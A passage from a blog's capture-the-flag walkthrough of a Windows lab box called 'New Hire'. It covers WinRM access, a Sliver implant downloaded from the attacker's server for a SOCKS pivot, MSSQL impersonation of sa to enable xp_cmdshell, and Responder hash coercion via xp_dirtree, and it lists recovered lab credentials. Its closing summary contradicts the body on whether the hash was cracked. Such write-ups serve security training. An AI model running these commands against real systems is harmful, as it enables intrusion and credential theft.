+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i 10.1.216.71 -u fred.green -p <span style="color:#e6db74">&#39;7ERRI9Q0YEfvJYF&#39;</span>
+</span></span></code></pre></div><p><img alt="WinRM as fred.green" loading="lazy" src="/images/hsm/new_hire/18.png"></p>
+<p>The user flag was on <code>fred.green</code>&rsquo;s desktop.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>type C:\Users\fred.green\desktop\user.txt
+</span></span></code></pre></div><p><img alt="User flag" loading="lazy" src="/images/hsm/new_hire/19.png"></p>
+<p><code>fred.green</code> had no useful group memberships.</p>
+<p><img alt="fred.green groups" loading="lazy" src="/images/hsm/new_hire/20.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation<a hidden class="anchor" aria-hidden="true" href="#privilege-escalation">#</a></h2>
+<h3 id="mssql-discovery">MSSQL Discovery<a hidden class="anchor" aria-hidden="true" href="#mssql-discovery">#</a></h3>
+<p>On the root of <code>C:</code>, I found a <code>SQL2025</code> directory.</p>
+<p><img alt="SQL2025 directory" loading="lazy" src="/images/hsm/new_hire/21.png"></p>
+<p>I did not have permission to access it.</p>
+<p><img alt="Access denied" loading="lazy" src="/images/hsm/new_hire/22.png"></p>
+<p>Checking local listening ports revealed Microsoft SQL Server on its default port, <code>1433</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>netstat -ano
+</span></span></code></pre></div><p><img alt="netstat showing MSSQL" loading="lazy" src="/images/hsm/new_hire/23.png"></p>
+<hr>
+<h3 id="pivot-with-sliver">Pivot with Sliver<a hidden class="anchor" aria-hidden="true" href="#pivot-with-sliver">#</a></h3>
+<p>To reach the internal MSSQL service, I used a Sliver implant and SOCKS5 proxy.</p>
+<p>I generated a Windows payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>generate --mtls 10.200.133.224:443 --os windows --arch amd64 --format exe --save helper.exe
+</span></span></code></pre></div><p><img alt="Sliver generate" loading="lazy" src="/images/hsm/new_hire/24.png"></p>
+<p>I hosted the payload and downloaded it on the target.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python3 -m http.server <span style="color:#ae81ff">8000</span>
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>wget http<span style="color:#960050;background-color:#1e0010">:</span>//<span style="color:#ae81ff">10.200</span>.133.<span style="color:#ae81ff">224</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">8000</span>/helper.exe -o helper.exe
+</span></span></code></pre></div><p>I started the mTLS listener, caught the session, and started a SOCKS5 proxy.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mtls -L 0.0.0.0 -l 443
+</span></span><span style="display:flex;"><span>socks5 start
+</span></span></code></pre></div><p><img alt="Sliver session and SOCKS5" loading="lazy" src="/images/hsm/new_hire/25.png"></p>
+<p>I added the proxy to <code>/etc/proxychains.conf</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>socks5 127.0.0.1 1081
+</span></span></code></pre></div><p><img alt="proxychains config" loading="lazy" src="/images/hsm/new_hire/26.png"></p>
+<hr>
+<h3 id="mssql-access">MSSQL Access<a hidden class="anchor" aria-hidden="true" href="#mssql-access">#</a></h3>
+<p>Through the proxy, I connected to MSSQL as <code>fred.green</code> using Windows authentication.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>proxychains4 mssqlclient.py fred.green:<span style="color:#e6db74">&#39;7ERRI9Q0YEfvJYF&#39;</span>@10.1.216.71 -windows-auth
+</span></span></code></pre></div><p><img alt="mssqlclient connection" loading="lazy" src="/images/hsm/new_hire/27.png"></p>
+<p><img alt="MSSQL shell" loading="lazy" src="/images/hsm/new_hire/28.png"></p>
+<p>I tried to enable <code>xp_cmdshell</code>, but the current user did not have permission.</p>
+<p><img alt="xp_cmdshell permission denied" loading="lazy" src="/images/hsm/new_hire/29.png"></p>
+<p>I enumerated the databases. The available ones were <code>master</code>, <code>tempdb</code>, <code>model</code>, and <code>msdb</code>.</p>
+<p><img alt="Database enumeration" loading="lazy" src="/images/hsm/new_hire/30.png"></p>
+<p>I checked for impersonation opportunities.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>enum_impersonate
+</span></span></code></pre></div><p><img alt="Impersonation results" loading="lazy" src="/images/hsm/new_hire/31.png"></p>
+<p>Impersonating <code>sa</code> as a database user did not work, but <code>exec_as_login</code> did.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>exec_as_user sa
+</span></span><span style="display:flex;"><span>exec_as_login sa
+</span></span></code></pre></div><p><img alt="exec_as_login sa" loading="lazy" src="/images/hsm/new_hire/32.png"></p>
+<p>As <code>sa</code>, I enabled <code>xp_cmdshell</code> and confirmed command execution.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>enable_xp_cmdshell
+</span></span><span style="display:flex;"><span>xp_cmdshell whoami
+</span></span></code></pre></div><p><img alt="xp_cmdshell enabled" loading="lazy" src="/images/hsm/new_hire/33.png"></p>
+<p><img alt="xp_cmdshell whoami" loading="lazy" src="/images/hsm/new_hire/34.png"></p>
+<hr>
+<h3 id="sysadmin">sysadmin<a hidden class="anchor" aria-hidden="true" href="#sysadmin">#</a></h3>
+<p>With command execution available, I coerced an SMB authentication to my listener using <code>xp_dirtree</code> and captured the hash with Responder.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>responder -I tun0
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>xp_dirtree \\10.200.133.224\test
+</span></span></code></pre></div><p><img alt="Responder captured sysadmin hash" loading="lazy" src="/images/hsm/new_hire/35.png"></p>
+<p>Instead of cracking the NetNTLMv2 hash, I used <code>xp_cmdshell</code> to get a reverse shell as <code>sysadmin</code>.</p>
+<p><img alt="Reverse shell as sysadmin" loading="lazy" src="/images/hsm/new_hire/36.png"></p>
+<p>After landing as <code>sysadmin</code>, I enumerated the profile and found an <code>ssh.lnk</code> file in <code>C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents</code>.</p>
+<p><img alt="sysadmin documents" loading="lazy" src="/images/hsm/new_hire/37.png"></p>
+<p>Reading the shortcut revealed the stored password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>type ssh.lnk
+</span></span></code></pre></div><p><img alt="ssh.lnk contents" loading="lazy" src="/images/hsm/new_hire/38.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>sysadmin:RRxcgEJSpZPnQAR90
+</span></span></code></pre></div><hr>
+<h2 id="tools">Tools<a hidden class="anchor" aria-hidden="true" href="#tools">#</a></h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pipx install netexec evil-winrm-py
+</span></span></code></pre></div><ul>
+<li><strong>Sliver:</strong> <a href="https://github.com/BishopFox/sliver">GitHub releases</a></li>
+<li><strong>Responder:</strong> <code>git clone https://github.com/lgandx/Responder</code></li>
+</ul>
+<hr>
+<h2 id="credentials">Credentials<a hidden class="anchor" aria-hidden="true" href="#credentials">#</a></h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>MegaCorp2026!                 # default new-employee password
+</span></span><span style="display:flex;"><span>tim.torner:MegaCorp2026!      # SMB
+</span></span><span style="display:flex;"><span>jose.catillo:MegaCorp2026!    # SMB
+</span></span><span style="display:flex;"><span>princess                      # KeePass master password
+</span></span><span style="display:flex;"><span>fred.green:7ERRI9Q0YEfvJYF    # WinRM / MSSQL
+</span></span><span style="display:flex;"><span>sysadmin:RRxcgEJSpZPnQAR90    # recovered from ssh.lnk
+</span></span></code></pre></div><h2 id="flags">Flags<a hidden class="anchor" aria-hidden="true" href="#flags">#</a></h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:{user_flag}
+</span></span></code></pre></div><hr>
+<h2 id="summary">Summary<a hidden class="anchor" aria-hidden="true" href="#summary">#</a></h2>
+<p>Guest SMB access exposed HR onboarding documents containing a default password, which worked for two enumerated users. One of those users could read the IT share, where a KeePass database yielded <code>fred.green</code> credentials and WinRM access. Local MSSQL was only reachable internally, so a Sliver SOCKS5 pivot was used to reach it. Inside MSSQL, <code>fred.green</code> could impersonate <code>sa</code>, enabling <code>xp_cmdshell</code> and coercing an SMB authentication that leaked the <code>sysadmin</code> NetNTLMv2 hash. Cracking that hash provided the final privileged credentials.</p>
+
+
+  </div>
+
+  <footer class="post-footer">
+    <ul class="post-tags">
+      <li><a href="https://nvru.github.io/tags/ctf/">Ctf</a></li>
+      <li><a href="https://nvru.github.io/tags/walkthrough/">Walkthrough</a></li>
+      <li><a href="https://nvru.github.io/tags/windows/">Windows</a></li>
+      <li><a href="https://nvru.github.io/tags/smb/">Smb</a></li>
+      <li><a href="https://nvru.github.io/tags/keepass/">Keepass</a></li>
+      <li><a href="https://nvru.github.io/tags/mssql/">Mssql</a></li>
+      <li><a href="https://nvru.github.io/tags/sliver/">Sliver</a></li>
+      <li><a href="https://nvru.github.io/tags/proxychains/">Proxychains</a></li>
+      <li><a href="https://nvru.github.io/tags/privilege-escalation/">Privilege-Escalation</a></li>
+      <li><a href="https://nvru.github.io/tags/oscp-like/">Oscp-Like</a></li>
+      <li><a href="https://nvru.github.io/tags/easy/">Easy</a></li>
+    </ul>
+<nav class="paginav">
+  <a class="next" href="https://nvru.github.io/walkthrough/hsm/edge/">
+    <span class="title">Next »</span>
+    <span>Edge - Walkthrough</span>
+  </a>
+</nav>
+
+
+<ul class="share-buttons">
+    <li>
+        <a target="_blank" rel="noopener noreferrer" aria-label="share New Hire - Walkthrough on x"
+            href="https://x.com/intent/tweet/?text=New%20Hire%20-%20Walkthrough&amp;url=https%3a%2f%2fnvru.github.io%2fwalkthrough%2fhsm%2fnew_hire%2f&amp;hashtags=ctf%2cwalkthrough%2cwindows%2csmb%2ckeepass%2cmssql%2csliver%2cproxychains%2cprivilege-escalation%2coscp-like%2ceasy">
+            <svg version="1.1" viewBox="0 0 512 512" xml:space="preserve" height="30px" width="30px" fill="currentColor">
+                <path
+                    d="M512 62.554 L 512 449.446 C 512 483.97 483.97 512 449.446 512 L 62.554 512 C 28.03 512 0 483.97 0 449.446 L 0 62.554 C 0 28.03 28.029 0 62.554 0 L 449.446 0 C 483.971 0 512 28.03 512 62.554 Z M 269.951 190.75 L 182.567 75.216 L 56 75.216 L 207.216 272.95 L 63.9 436.783 L 125.266 436.783 L 235.9 310.383 L 332.567 436.783 L 456 436.783 L 298.367 228.367 L 432.367 75.216 L 371.033 75.216 Z M 127.633 110 L 164.101 110 L 383.481 400.065 L 349.5 400.065 Z" />
+            </svg>
+        </a>
+    </li>
+    <li>
+        <a target="_blank" rel="noopener noreferrer" aria-label="share New Hire - Walkthrough on linkedin"
+            href="https://www.linkedin.com/shareArticle?mini=true&amp;url=https%3a%2f%2fnvru.github.io%2fwalkthrough%2fhsm%2fnew_hire%2f&amp;title=New%20Hire%20-%20Walkthrough&amp;summary=New%20Hire%20-%20Walkthrough&amp;source=https%3a%2f%2fnvru.github.io%2fwalkthrough%2fhsm%2fnew_hire%2f">
+            <svg version="1.1" viewBox="0 0 512 512" xml:space="preserve" height="30px" width="30px" fill="currentColor">
+                <path
+                    d="M449.446,0c34.525,0 62.554,28.03 62.554,62.554l0,386.892c0,34.524 -28.03,62.554 -62.554,62.554l-386.892,0c-34.524,0 -62.554,-28.03 -62.554,-62.554l0,-386.892c0,-34.524 28.029,-62.554 62.554,-62.554l386.892,0Zm-288.985,423.278l0,-225.717l-75.04,0l0,225.717l75.04,0Zm270.539,0l0,-129.439c0,-69.333 -37.018,-101.586 -86.381,-101.586c-39.804,0 -57.634,21.891 -67.617,37.266l0,-31.958l-75.021,0c0.995,21.181 0,225.717 0,225.717l75.02,0l0,-126.056c0,-6.748 0.486,-13.492 2.474,-18.315c5.414,-13.475 17.767,-27.434 38.494,-27.434c27.135,0 38.007,20.707 38.007,51.037l0,120.768l75.024,0Zm-307.552,-334.556c-25.674,0 -42.448,16.879 -42.448,39.002c0,21.658 16.264,39.002 41.455,39.002l0.484,0c26.165,0 42.452,-17.344 42.452,-39.002c-0.485,-22.092 -16.241,-38.954 -41.943,-39.002Z" />
+            </svg>
+        </a>
+    </li>
+    <li>
+        <a target="_blank" rel="noopener noreferrer" aria-label="share New Hire - Walkthrough on reddit"
+            href="https://reddit.com/submit?url=https%3a%2f%2fnvru.github.io%2fwalkthrough%2fhsm%2fnew_hire%2f&title=New%20Hire%20-%20Walkthrough">
+            <svg version="1.1" viewBox="0 0 512 512" xml:space="preserve" height="30px" width="30px" fill="currentColor">
+                <path
+                    d="M449.446,0c34.525,0 62.554,28.03 62.554,62.554l0,386.892c0,34.524 -28.03,62.554 -62.554,62.554l-386.892,0c-34.524,0 -62.554,-28.03 -62.554,-62.554l0,-386.892c0,-34.524 28.029,-62.554 62.554,-62.554l386.892,0Zm-3.446,265.638c0,-22.964 -18.616,-41.58 -41.58,-41.58c-11.211,0 -21.361,4.457 -28.841,11.666c-28.424,-20.508 -67.586,-33.757 -111.204,-35.278l18.941,-89.121l61.884,13.157c0.756,15.734 13.642,28.29 29.56,28.29c16.407,0 29.706,-13.299 29.706,-29.701c0,-16.403 -13.299,-29.702 -29.706,-29.702c-11.666,0 -21.657,6.792 -26.515,16.578l-69.105,-14.69c-1.922,-0.418 -3.939,-0.042 -5.585,1.036c-1.658,1.073 -2.811,2.761 -3.224,4.686l-21.152,99.438c-44.258,1.228 -84.046,14.494 -112.837,35.232c-7.468,-7.164 -17.589,-11.591 -28.757,-11.591c-22.965,0 -41.585,18.616 -41.585,41.58c0,16.896 10.095,31.41 24.568,37.918c-0.639,4.135 -0.99,8.328 -0.99,12.576c0,63.977 74.469,115.836 166.33,115.836c91.861,0 166.334,-51.859 166.334,-115.836c0,-4.218 -0.347,-8.387 -0.977,-12.493c14.564,-6.47 24.735,-21.034 24.735,-38.001Zm-119.474,108.193c-20.27,20.241 -59.115,21.816 -70.534,21.816c-11.428,0 -50.277,-1.575 -70.522,-21.82c-3.007,-3.008 -3.007,-7.882 0,-10.889c3.003,-2.999 7.882,-3.003 10.885,0c12.777,12.781 40.11,17.317 59.637,17.317c19.522,0 46.86,-4.536 59.657,-17.321c3.016,-2.999 7.886,-2.995 10.885,0.008c3.008,3.011 3.003,7.882 -0.008,10.889Zm-5.23,-48.781c-16.373,0 -29.701,-13.324 -29.701,-29.698c0,-16.381 13.328,-29.714 29.701,-29.714c16.378,0 29.706,13.333 29.706,29.714c0,16.374 -13.328,29.698 -29.706,29.698Zm-160.386,-29.702c0,-16.381 13.328,-29.71 29.714,-29.71c16.369,0 29.689,13.329 29.689,29.71c0,16.373 -13.32,29.693 -29.689,29.693c-16.386,0 -29.714,-13.32 -29.714,-29.693Z" />
+            </svg>
+        </a>
+    </li>
+    <li>
+        <a target="_blank" rel="noopener noreferrer" aria-label="share New Hire - Walkthrough on facebook"
+            href="https://facebook.com/sharer/sharer.php?u=https%3a%2f%2fnvru.github.io%2fwalkthrough%2fhsm%2fnew_hire%2f">
+            <svg version="1.1" viewBox="0 0 512 512" xml:space="preserve" height="30px" width="30px" fill="currentColor">
+                <path
+                    d="M449.446,0c34.525,0 62.554,28.03 62.554,62.554l0,386.892c0,34.524 -28.03,62.554 -62.554,62.554l-106.468,0l0,-192.915l66.6,0l12.672,-82.621l-79.272,0l0,-53.617c0,-22.603 11.073,-44.636 46.58,-44.636l36.042,0l0,-70.34c0,0 -32.71,-5.582 -63.982,-5.582c-65.288,0 -107.96,39.569 -107.96,111.204l0,62.971l-72.573,0l0,82.621l72.573,0l0,192.915l-191.104,0c-34.524,0 -62.554,-28.03 -62.554,-62.554l0,-386.892c0,-34.524 28.029,-62.554 62.554,-62.554l386.892,0Z" />
+            </svg>
+        </a>
+    </li>
+    <li>
+        <a target="_blank" rel="noopener noreferrer" aria-label="share New Hire - Walkthrough on whatsapp"
+            href="https://api.whatsapp.com/send?text=New%20Hire%20-%20Walkthrough%20-%20https%3a%2f%2fnvru.github.io%2fwalkthrough%2fhsm%2fnew_hire%2f">
+            <svg version="1.1" viewBox="0 0 512 512" xml:space="preserve" height="30px" width="30px" fill="currentColor">
+                <path
+                    d="M449.446,0c34.525,0 62.554,28.03 62.554,62.554l0,386.892c0,34.524 -28.03,62.554 -62.554,62.554l-386.892,0c-34.524,0 -62.554,-28.03 -62.554,-62.554l0,-386.892c0,-34.524 28.029,-62.554 62.554,-62.554l386.892,0Zm-58.673,127.703c-33.842,-33.881 -78.847,-52.548 -126.798,-52.568c-98.799,0 -179.21,80.405 -179.249,179.234c-0.013,31.593 8.241,62.428 23.927,89.612l-25.429,92.884l95.021,-24.925c26.181,14.28 55.659,21.807 85.658,21.816l0.074,0c98.789,0 179.206,-80.413 179.247,-179.243c0.018,-47.895 -18.61,-92.93 -52.451,-126.81Zm-126.797,275.782l-0.06,0c-26.734,-0.01 -52.954,-7.193 -75.828,-20.767l-5.441,-3.229l-56.386,14.792l15.05,-54.977l-3.542,-5.637c-14.913,-23.72 -22.791,-51.136 -22.779,-79.287c0.033,-82.142 66.867,-148.971 149.046,-148.971c39.793,0.014 77.199,15.531 105.329,43.692c28.128,28.16 43.609,65.592 43.594,105.4c-0.034,82.149 -66.866,148.983 -148.983,148.984Zm81.721,-111.581c-4.479,-2.242 -26.499,-13.075 -30.604,-14.571c-4.105,-1.495 -7.091,-2.241 -10.077,2.241c-2.986,4.483 -11.569,14.572 -14.182,17.562c-2.612,2.988 -5.225,3.364 -9.703,1.12c-4.479,-2.241 -18.91,-6.97 -36.017,-22.23c-13.314,-11.876 -22.304,-26.542 -24.916,-31.026c-2.612,-4.484 -0.279,-6.908 1.963,-9.14c2.016,-2.007 4.48,-5.232 6.719,-7.847c2.24,-2.615 2.986,-4.484 4.479,-7.472c1.493,-2.99 0.747,-5.604 -0.374,-7.846c-1.119,-2.241 -10.077,-24.288 -13.809,-33.256c-3.635,-8.733 -7.327,-7.55 -10.077,-7.688c-2.609,-0.13 -5.598,-0.158 -8.583,-0.158c-2.986,0 -7.839,1.121 -11.944,5.604c-4.105,4.484 -15.675,15.32 -15.675,37.364c0,22.046 16.048,43.342 18.287,46.332c2.24,2.99 31.582,48.227 76.511,67.627c10.685,4.615 19.028,7.371 25.533,9.434c10.728,3.41 20.492,2.929 28.209,1.775c8.605,-1.285 26.499,-10.833 30.231,-21.295c3.732,-10.464 3.732,-19.431 2.612,-21.298c-1.119,-1.869 -4.105,-2.99 -8.583,-5.232Z" />
+            </svg>
+        </a>
+    </li>
+    <li>
+        <a target="_blank" rel="noopener noreferrer" aria-label="share New Hire - Walkthrough on telegram"
+            href="https://telegram.me/share/url?text=New%20Hire%20-%20Walkthrough&amp;url=https%3a%2f%2fnvru.github.io%2fwalkthrough%2fhsm%2fnew_hire%2f">
+            <svg version="1.1" xml:space="preserve" viewBox="2 2 28 28" height="30px" width="30px" fill="currentColor">
+                <path
+                    d="M26.49,29.86H5.5a3.37,3.37,0,0,1-2.47-1,3.35,3.35,0,0,1-1-2.47V5.48A3.36,3.36,0,0,1,3,3,3.37,3.37,0,0,1,5.5,2h21A3.38,3.38,0,0,1,29,3a3.36,3.36,0,0,1,1,2.46V26.37a3.35,3.35,0,0,1-1,2.47A3.38,3.38,0,0,1,26.49,29.86Zm-5.38-6.71a.79.79,0,0,0,.85-.66L24.73,9.24a.55.55,0,0,0-.18-.46.62.62,0,0,0-.41-.17q-.08,0-16.53,6.11a.59.59,0,0,0-.41.59.57.57,0,0,0,.43.52l4,1.24,1.61,4.83a.62.62,0,0,0,.63.43.56.56,0,0,0,.4-.17L16.54,20l4.09,3A.9.9,0,0,0,21.11,23.15ZM13.8,20.71l-1.21-4q8.72-5.55,8.78-5.55c.15,0,.23,0,.23.16a.18.18,0,0,1,0,.06s-2.51,2.3-7.52,6.8Z" />
+            </svg>
+        </a>
+    </li>
+    <li>
+        <a target="_blank" rel="noopener noreferrer" aria-label="share New Hire - Walkthrough on ycombinator"
+            href="https://news.ycombinator.com/submitlink?t=New%20Hire%20-%20Walkthrough&u=https%3a%2f%2fnvru.github.io%2fwalkthrough%2fhsm%2fnew_hire%2f">
+            <svg version="1.1" xml:space="preserve" width="30px" height="30px" viewBox="0 0 512 512" fill="currentColor"
+                xmlns:inkscape="http://www.inkscape.org/namespaces/inkscape">
+                <path
+                    d="M449.446 0C483.971 0 512 28.03 512 62.554L512 449.446C512 483.97 483.97 512 449.446 512L62.554 512C28.03 512 0 483.97 0 449.446L0 62.554C0 28.03 28.029 0 62.554 0L449.446 0ZM183.8767 87.9921H121.8427L230.6673 292.4508V424.0079H281.3328V292.4508L390.1575 87.9921H328.1233L256 238.2489z" />
+            </svg>
+        </a>
+    </li>
+</ul>
+
+  </footer>
+</article>
+    </main>
+    
+<footer class="footer">
+        <span>&copy; 2026 <a href="https://nvru.github.io/">Null Blog</a></span> · 
+
+    
+    
+    <span>
+        Powered by
+        <a href="https://gohugo.io/?utm_source=papermod" rel="noopener" target="_blank">Hugo</a> &
+        <a href="https://github.com/adityatelange/hugo-PaperMod/" rel="noopener" target="_blank">PaperMod</a>
+    </span>
+</footer>
+<a href="#top" id="top-link" class="top-link hidden" aria-label="go to top" title="Go to Top (Alt + G)" accesskey="g">
+    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+        stroke-linecap="round" stroke-linejoin="round" class="feather feather-chevrons-up">
+        <polyline points="17 11 12 6 7 11"></polyline>
+        <polyline points="17 18 12 13 7 18"></polyline>
+    </svg>
+</a>
+
+<script>
+    let menu = document.getElementById('menu');
+    if (menu) {
+        
+        const scrollPosition = localStorage.getItem("menu-scroll-position");
+        if (scrollPosition) {
+            menu.scrollLeft = parseInt(scrollPosition, 10);
+        }
+        
+        
+        let menuScrollTimeout;
+        menu.addEventListener("scroll", function () {
+            clearTimeout(menuScrollTimeout);
+            menuScrollTimeout = setTimeout(function () {
+                localStorage.setItem("menu-scroll-position", menu.scrollLeft);
+            }, 150);
+        }, { passive: true });
+    }
+
+    document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+        anchor.addEventListener("click", function (e) {
+            e.preventDefault();
+            var id = this.getAttribute("href").substr(1);
+            const target = document.querySelector(`[id='${decodeURIComponent(id)}']`);
+            if (!window.matchMedia('(prefers-reduced-motion: reduce)').matches) {
+                target.scrollIntoView({
+                    behavior: "smooth"
+                });
+            } else {
+                target.scrollIntoView();
+            }
+            
+            
+            if (target.tabIndex < 0 && !target.hasAttribute("tabindex")) {
+                target.setAttribute("tabindex", "-1");
+            }
+            target.focus({ preventScroll: true });
+            if (id === "top") {
+                history.replaceState(null, null, " ");
+            } else {
+                history.pushState(null, null, `#${id}`);
+            }
+        });
+    });
+
+</script>
+<script>
+    var toplink = document.getElementById("top-link");
+    var scrollTicking = false;
+    
+    window.addEventListener("scroll", function () {
+        if (scrollTicking) {
+            return;
+        }
+        scrollTicking = true;
+        requestAnimationFrame(function () {
+            const scrollThreshold = window.innerHeight;
+            const shown = document.body.scrollTop > scrollThreshold || document.documentElement.scrollTop > scrollThreshold;
+            toplink.classList.toggle("hidden", !shown);
+            scrollTicking = false;
+        });
+    }, { passive: true });
+
+</script>
+<script>
+    document.getElementById("theme-toggle").addEventListener("click", () => {
+        const html = document.querySelector("html");
+        if (html.dataset.theme === "dark") {
+            html.dataset.theme = 'light';
+            localStorage.setItem("pref-theme", 'light');
+        } else {
+            html.dataset.theme = 'dark';
+            localStorage.setItem("pref-theme", 'dark');
+        }
+    })
+
+</script>
+<script>
+    document.querySelectorAll('pre > code').forEach((codeblock) => {
+        const container = codeblock.parentNode.parentNode;
+
+        const copybutton = document.createElement('button');
+        copybutton.classList.add('copy-code');
+        copybutton.innerHTML = 'copy';
+
+        function copyingDone() {
+            copybutton.innerHTML = 'copied!';
+            setTimeout(() => {
+                copybutton.innerHTML = 'copy';
+            }, 2000);
+        }
+
+        copybutton.addEventListener('click', (cb) => {
+            if ('clipboard' in navigator) {
+                navigator.clipboard.writeText(codeblock.textContent);
+                copyingDone();
+                return;
+            }
+
+            const range = document.createRange();
+            range.selectNodeContents(codeblock);
+            const selection = window.getSelection();
+            selection.removeAllRanges();
+            selection.addRange(range);
+            try {
+                document.execCommand('copy');
+                copyingDone();
+            } catch (e) { };
+            selection.removeRange(range);
+        });
+
+        if (container.classList.contains("highlight")) {
+            container.appendChild(copybutton);
+        } else if (container.parentNode.firstChild == container) {
+            
+        } else if (codeblock.parentNode.parentNode.parentNode.parentNode.parentNode.nodeName == "TABLE") {
+            
+            codeblock.parentNode.parentNode.parentNode.parentNode.parentNode.appendChild(copybutton);
+        } else {
+            
+            codeblock.parentNode.appendChild(copybutton);
+        }
+    });
+</script>
+</body>
+
+</html>
